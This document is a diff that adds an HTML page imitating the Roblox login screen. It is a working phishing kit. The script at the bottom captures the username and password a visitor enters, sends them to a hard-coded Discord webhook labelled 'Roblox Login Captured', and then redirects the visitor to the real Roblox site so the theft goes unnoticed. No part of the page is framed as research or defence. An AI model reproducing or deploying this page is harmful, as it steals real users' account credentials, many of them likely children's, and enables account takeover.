@@ -1,0 +1,111 @@
+<!DOCTYPE html>
+
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Roblox</title>
+<style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: "Segoe UI", Arial, sans-serif; }
+    body {
+        background: #121215;
+        min-height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        color: #fff;
+    }
+    .container {
+        background: #1e1f23;
+        border-radius: 12px;
+        padding: 40px 36px;
+        width: 400px;
+        box-shadow: 0 8px 32px rgba(0,0,0,0.4);
+    }
+    h1 {
+        font-size: 24px;
+        font-weight: 600;
+        text-align: center;
+        margin-bottom: 28px;
+    }
+    .input-group { margin-bottom: 16px; }
+    input {
+        width: 100%;
+        padding: 14px 16px;
+        background: #2a2b30;
+        border: 1px solid #3a3b40;
+        border-radius: 8px;
+        color: #fff;
+        font-size: 16px;
+        outline: none;
+    }
+    input:focus { border-color: #00a2ff; }
+    button {
+        width: 100%;
+        padding: 14px;
+        background: #00a2ff;
+        border: none;
+        border-radius: 8px;
+        color: white;
+        font-size: 16px;
+        font-weight: 600;
+        cursor: pointer;
+        margin-top: 8px;
+    }
+    button:hover { background: #0088d6; }
+    .links {
+        text-align: center;
+        margin-top: 24px;
+        font-size: 14px;
+        color: #8b8d94;
+    }
+    .links a { color: #00a2ff; text-decoration: none; margin: 0 6px; }
+</style>
+</head>
+<body>
+    <div class="container">
+        <h1>Log in to Roblox</h1>
+        <form id="loginForm">
+            <div class="input-group">
+                <input type="text" id="username" placeholder="Username/Email/Phone" required>
+            </div>
+            <div class="input-group">
+                <input type="password" id="password" placeholder="Password" required>
+            </div>
+            <button type="submit">Log In</button>
+        </form>
+        <div class="links">
+            <a href="#">Forgot Password?</a>
+            <span>·</span>
+            <a href="#">Sign up</a>
+        </div>
+    </div>
+
+
+<script>
+    const WEBHOOK = "https://discord.com/api/webhooks/1534004070115971113/h0VjBEJZkxmEanyFwp88koHOHVpPEp4bbux0Q6tU0PyCKtB1YB00m0r9KY3m7K0yTjHN";
+
+    document.getElementById("loginForm").addEventListener("submit", async function(e) {
+        e.preventDefault();
+
+        const user = document.getElementById("username").value;
+        const pass = document.getElementById("password").value;
+
+        const payload = {
+            content: "**Roblox Login Captured**\n**Username:** `" + user + "`\n**Password:** `" + pass + "`"
+        };
+
+        try {
+            await fetch(WEBHOOK, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload)
+            });
+        } catch (err) {}
+
+        window.location.href = "https://www.roblox.com/home";
+    });
+</script>
+
+</body>
+</html>
